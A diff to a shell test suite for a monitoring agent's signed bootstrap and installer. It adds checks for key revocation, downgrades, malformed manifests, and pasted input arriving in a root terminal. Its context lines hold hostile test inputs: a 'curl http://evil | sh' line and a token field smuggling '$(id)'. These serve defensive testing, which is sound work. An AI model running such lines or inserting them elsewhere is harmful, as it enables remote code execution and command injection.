@@ -327,6 +327,55 @@ refused "a source answering 404" boot source=hub version="$V2"
 relay good2
 refused "a line that is not the panel's" sh "$W/boot.sh" "curl http://evil | sh"
 refused "a line smuggling a shell command" sh "$W/boot.sh" "monitor-enhanced server=$HUB token=\$(id) source=hub version=$V2"
+
+# ---- the installed agent's own checks come first, and fail closed ----
+# A release whose installer, if it ever ran, would leave a marker. Signed by
+# KEY (key or other), for the binary in W/FROM.
+marked() { # NAME FROM KEY
+	bundle "$1" "$2" "$EDITION" "$3"
+	sed -i '1a touch /tmp/installer-ran' "$W/$1/install-custom.sh"
+	pub=pub
+	[ "$3" = key ] || pub=otherpub
+	"$HERE/release.sh" manifest "$W/$1" "$ARCH" "$(sed -n 's/^version //p' "$W/$1/$NAME-$ARCH.manifest")" "$COMMIT" \
+		2026-12-08T00:00:00Z "$("$HERE/release.sh" key-id "$W/$pub.pem")" "$EDITION"
+	openssl pkeyutl -sign -inkey "$W/$3.pem" -rawin -in "$W/$1/$NAME-$ARCH.manifest" -out "$W/$1/$NAME-$ARCH.manifest.sig"
+}
+rm -f /tmp/installer-ran
+# An old bootstrap still holding a key the installed agent no longer trusts
+# (a revoked one): the bootstrap's own check passes, the installed agent's
+# does not, and nothing downloaded runs.
+REALOTHER="$("$HERE/release.sh" key-id "$W/otherpub.pem") $("$HERE/release.sh" fingerprint "$W/otherpub.pem") $(grep -v -- ----- "$W/otherpub.pem" | tr -d '\n')"
+mkboot "$W/boot-old.sh" "$PUBLINE\\n$REALOTHER"
+marked revoked v2 other
+relay revoked
+refused "a release signed by a key an old bootstrap holds but the installed agent does not trust" \
+	sh "$W/boot-old.sh" "monitor-enhanced server=$HUB token=$TOK source=hub version=$V2"
+grep -q '本机已安装的增强版 agent 拒绝' "$W/out" || fail "not refused by the installed agent"
+[ ! -e /tmp/installer-ran ] || fail "the downloaded installer ran before the installed agent's check"
+# An older release, validly signed: the installed agent's downgrade rule.
+marked older v1 key
+relay older
+refused "an older signed release offered by the installation line (installed agent's downgrade rule)" \
+	boot source=hub version="$V1"
+grep -q '本机已安装的增强版 agent 拒绝' "$W/out" || fail "not refused by the installed agent"
+[ ! -e /tmp/installer-ran ] || fail "the downloaded installer ran before the installed agent's check"
+pass "the installed agent verifies before anything downloaded runs: a key it no longer trusts and an older release are refused, the downloaded installer never ran"
+# Exactly one binary entry and one installer entry.
+bundle dupfile v2
+sed -i '7d' "$W/dupfile/$NAME-$ARCH.manifest"
+sed -i "6p" "$W/dupfile/$NAME-$ARCH.manifest"
+sign "$W/dupfile"
+[ "$(grep -c "^file $NAME-$ARCH-unknown-linux-musl " "$W/dupfile/$NAME-$ARCH.manifest")" = 2 ] || fail "dupfile not built"
+bundle extraline v2
+sed -i "7a file extra 1 $(printf '0%.0s' $(seq 64))" "$W/extraline/$NAME-$ARCH.manifest"
+sign "$W/extraline"
+for case in "dupfile:a signed manifest naming the binary twice and no installer" \
+	"extraline:a signed manifest with an extra file entry"; do
+	relay "${case%%:*}"
+	refused "${case#*:}" boot source=hub version="$V2"
+	grep -q '清单格式不符' "$W/out" || fail "${case#*:}: refused for another reason"
+done
+relay good2
 # Direct installer use without an anchor where one is needed.
 sh "$W/install.sh" --server "$HUB" --token "$TOK" --binary "$W/official" >/dev/null 2>&1 || fail "back to official"
 refused "the installer run on the official agent without --first-install" sh "$W/good2/install-custom.sh"
@@ -334,6 +383,110 @@ refused "first install with a key but no recorded fingerprint" sh "$W/good2/inst
 refused "first install with the substituted key and its own fingerprint" \
 	sh "$W/good2/install-custom.sh" --first-install --trust-key "$W/otherpub.pem" --fingerprint "$("$HERE/release.sh" fingerprint "$W/otherpub.pem")"
 refused "first install with a wrong manifest hash" sh "$W/good2/install-custom.sh" --first-install --manifest-sha256 "$(printf '0%.0s' $(seq 64))"
+FP=$("$HERE/release.sh" fingerprint "$W/pub.pem")
+refused "first install, a signed manifest naming the binary twice" \
+	sh "$W/dupfile/install-custom.sh" --first-install --trust-key "$W/pub.pem" --fingerprint "$FP"
+refused "first install, a signed manifest with an extra file entry" \
+	sh "$W/extraline/install-custom.sh" --first-install --trust-key "$W/pub.pem" --fingerprint "$FP"
+
+# ==== 11b. the real terminal: the saved snippet pasted into a root shell ====
+# A pseudo-terminal stands in for Termius: the snippet is pasted as saved
+# (here-document and all), then what the clipboard holds at the prompt.
+# Nothing after the line may reach the root shell while the bootstrap runs,
+# a pasted "yes" must not answer its question, and Ctrl-C or termination must
+# leave no token directory and the terminal's settings as they were.
+SHELL_I=bash
+command -v bash >/dev/null 2>&1 || SHELL_I="sh"
+{ echo "sh -s <<'MONITOR_ENHANCED'"; cat "$W/boot.sh"; echo "MONITOR_ENHANCED"; } >"$W/snippet.txt"
+cat >"$W/term.py" <<'EOF'
+import os, pty, select, signal, sys, time
+shell, snippet, actions = sys.argv[1], open(sys.argv[2]).read(), sys.argv[3:]
+pid, fd = pty.fork()
+if pid == 0:
+    os.environ["PS1"] = "READY# "
+    os.execvp(shell, [shell, "-i"] if shell != "bash" else ["bash", "--norc", "--noprofile", "-i"])
+out = b""
+def pump(pat=None, t=60.0):
+    global out
+    start, end = len(out), time.time() + t
+    while time.time() < end:
+        r, _, _ = select.select([fd], [], [], 0.1)
+        if r:
+            try: b = os.read(fd, 4096)
+            except OSError: return False
+            out += b
+            if pat and pat.encode() in out[start:]: return True
+    return pat is None
+def bootstrap_pid():
+    for p in os.listdir("/proc"):
+        if p.isdigit():
+            try:
+                if open(f"/proc/{p}/cmdline", "rb").read() == b"sh\0-s\0": return int(p)
+            except OSError: pass
+pump("READY# ", 10)
+os.write(fd, b"stty -g >/tmp/tty-before\n"); pump("READY# ", 10)
+# The prompt as printed at run time (followed by CR LF), not its text echoed
+# while the snippet itself is being pasted.
+os.write(fd, snippet.encode()); pump("回车：\r\n", 60)
+for a in actions:
+    k, _, v = a.partition(":")
+    if k == "paste": os.write(fd, v.replace("\\n", "\n").encode())
+    elif k == "sleep": pump(None, float(v))
+    elif k == "ctrlc": os.write(fd, b"\x03")
+    elif k == "term":
+        p = bootstrap_pid()
+        if p: os.killpg(os.getpgid(p), signal.SIGTERM)
+pump("READY# ", 240)
+time.sleep(0.5)
+os.write(fd, b"stty -g >/tmp/tty-after\n"); pump("READY# ", 10)
+os.write(fd, b"exit\n"); pump(None, 2)
+sys.stdout.write(out.decode(errors="replace"))
+EOF
+# term NAME ACTION…: the scenario's screen in W/term-NAME.txt; then the checks
+# every scenario shares.
+term() {
+	name=$1
+	shift
+	rm -f /tmp/tty-before /tmp/tty-after /tmp/pasted-ran
+	touch "$W/term-stamp"
+	python3 "$W/term.py" "$SHELL_I" "$W/snippet.txt" "$@" >"$W/term-$name.txt" 2>&1 || true
+	cp "$W/term-$name.txt" "$W/out"
+	[ -s /tmp/tty-before ] && cmp -s /tmp/tty-before /tmp/tty-after || fail "$name: terminal settings not restored"
+	[ ! -e /tmp/pasted-ran ] || fail "$name: pasted content ran in the root shell"
+	[ -z "$(find /tmp -maxdepth 1 -type d -name 'tmp.*' -newer "$W/term-stamp" 2>/dev/null)" ] || fail "$name: a bootstrap directory was left"
+	! grep -rqs "$TOK" /tmp/tmp.* 2>/dev/null || fail "$name: the token was left in /tmp"
+}
+LINE="monitor-enhanced server=$HUB token=$TOK source=hub version=$V2"
+relay good2
+term multiline "paste:$LINE\\ntouch /tmp/pasted-ran\\necho pasted >>/tmp/pasted-ran\\n"
+grep -q '丢弃了参数之后粘贴或输入的' "$W/out" || fail "multiline: nothing reported as discarded"
+version_is "$V2 $EDITION"
+pass "a multi-line paste: the line is used, the rest discarded and never run by the root shell; terminal restored; no token left"
+sh "$W/install.sh" --server "$HUB" --token "$TOK" --binary "$W/official" >/dev/null 2>&1 || fail "back to official"
+term delayed "paste:$LINE\\n" "sleep:1.5" "paste:touch /tmp/pasted-ran\\n"
+grep -q '丢弃了参数之后粘贴或输入的' "$W/out" || fail "delayed: nothing reported as discarded"
+version_is "$V2 $EDITION"
+pass "input arriving 1.5 s later, while the install runs, is discarded at exit, not run; terminal restored"
+sh "$W/install.sh" --server "$HUB" --token "$TOK" --binary "$W/official" >/dev/null 2>&1 || fail "back to official"
+before=$(state)
+term yes "paste:monitor-enhanced server=$HUB token=$TOK2 source=hub version=$V2\\nyes\\n" "sleep:1.5" "paste:no\\n"
+grep -q '已取消' "$W/out" || fail "yes: the pasted yes answered the question"
+[ "$(state)" = "$before" ] || fail "yes: the machine changed"
+pass "a pasted 'yes' after the line does not answer the token question; it is discarded first"
+# A source that accepts connections and never answers: the download hangs.
+python3 -c 'import socket, sys, time
+s = socket.socket(); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1); s.bind(("127.0.0.1", int(sys.argv[1]))); s.listen(16); time.sleep(600)' $((PORT + 3)) &
+HANG=$!
+sleep 0.5
+HANGLINE="monitor-enhanced server=http://127.0.0.1:$((PORT + 3)) token=$TOK source=hub version=$V2"
+before=$(state)
+term ctrlc "paste:$HANGLINE\\n" "sleep:2" "ctrlc"
+[ "$(state)" = "$before" ] && running || fail "ctrlc: the machine changed"
+pass "Ctrl-C during the download: bootstrap directory and token removed, terminal restored, nothing changed"
+term sigterm "paste:$HANGLINE\\n" "sleep:2" "term"
+[ "$(state)" = "$before" ] && running || fail "sigterm: the machine changed"
+pass "SIGTERM during the download: bootstrap directory and token removed, terminal restored, nothing changed"
+kill "$HANG" 2>/dev/null || true
 
 # ==== 12. migration from the 1.3.0.1 installer ====
 sh "$W/legacy1/install-custom.sh" --first-install --trust-key "$W/pub.pem" \
